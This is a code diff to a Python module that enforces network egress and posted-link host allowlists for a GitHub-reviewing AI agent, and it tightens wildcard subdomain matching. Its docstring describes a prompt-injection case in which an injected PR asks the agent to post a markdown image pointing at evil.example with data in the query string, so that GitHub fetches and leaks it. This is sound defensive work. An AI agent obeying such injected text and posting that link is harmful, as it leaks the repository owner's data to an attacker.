@@ -3,7 +3,9 @@
 Two separate allowlists, because they protect against different things:
 
 - **Egress hosts** are the hosts this process may open network connections
-  to (GitHub's API, Groq's API, localhost for the dashboard).
+  to: exactly the list B's tools need (GitHub API and archive downloads, CI
+  log redirects, Groq, PyPI for the Docker install step), plus loopback for
+  the dashboard.
   ``install_egress_guard`` enforces it for the whole process with a Python
   audit hook on DNS resolution, so it covers ``requests``, ``urllib``,
   ``httpx`` (the Groq SDK) and anything else, without touching B's tool code.
@@ -12,9 +14,14 @@ Two separate allowlists, because they protect against different things:
   injected PR can ask the agent to post ``![x](https://evil.example/?d=...)``;
   GitHub then fetches that URL, leaking whatever was put in the query string.
   ``extract_link_hosts`` finds those hosts so the Guard can block the post.
+  ``*.blob.core.windows.net`` is deliberately egress-only: anyone can create
+  a storage account there and read its access logs, so allowing it in posted
+  links would reopen the image-URL exfiltration path.
 
-Patterns are exact host names, or ``*.example.com`` for any subdomain of
-example.com (but not example.com itself; list it separately if wanted).
+Patterns are exact host names, or ``*.example.com`` for any real subdomain of
+example.com (one or more valid DNS labels in front, so ``evilexample.com``,
+``example.com.evil.test`` and ``..example.com`` do not match). The apex
+example.com itself is not matched; list it separately if wanted.
 
 Limitation of the egress hook: it sees host names at DNS-resolution time
 (``socket.getaddrinfo``/``gethostbyname``) and URLs opened by ``urllib``.
@@ -32,24 +39,35 @@ from typing import Any, Callable, Iterable
 from urllib.parse import urlsplit
 
 DEFAULT_EGRESS_HOSTS: tuple[str, ...] = (
+    # B's full outbound list (src/tools/)
     "api.github.com",
-    "github.com",
-    "uploads.github.com",
+    "codeload.github.com",
+    "pipelines.actions.githubusercontent.com",
+    "*.blob.core.windows.net",            # CI log redirects (signed URLs chosen by GitHub)
     "api.groq.com",
+    "pypi.org",                           # Docker install step
+    "files.pythonhosted.org",
+    # loopback for the dashboard
     "localhost",
     "127.0.0.1",
     "::1",
 )
 
+# Hosts posted text may link to. No blob wildcard here (see module docstring).
 DEFAULT_LINK_HOSTS: tuple[str, ...] = (
     "github.com",
-    "*.github.com",
+    "*.github.com",                       # includes api. and codeload.
+    "pipelines.actions.githubusercontent.com",
+    "api.groq.com",
+    "pypi.org",
+    "files.pythonhosted.org",
     "docs.python.org",
     "peps.python.org",
-    "pypi.org",
 )
 
 _MAX_HOST_IN_REASON = 80
+# One or more dot-separated DNS labels (letters, digits, inner hyphens).
+_LABELS = re.compile(r"[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?(?:\.[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?)*")
 
 
 def normalize_host(host: Any) -> str:
@@ -74,7 +92,7 @@ def host_allowed(host: Any, patterns: Iterable[str]) -> bool:
         p = normalize_host(raw)
         if p.startswith("*."):
             suffix = p[1:]                         # ".example.com"
-            if h.endswith(suffix) and len(h) > len(suffix):
+            if h.endswith(suffix) and _LABELS.fullmatch(h[:-len(suffix)]):
                 return True
         elif h == p:
             return True
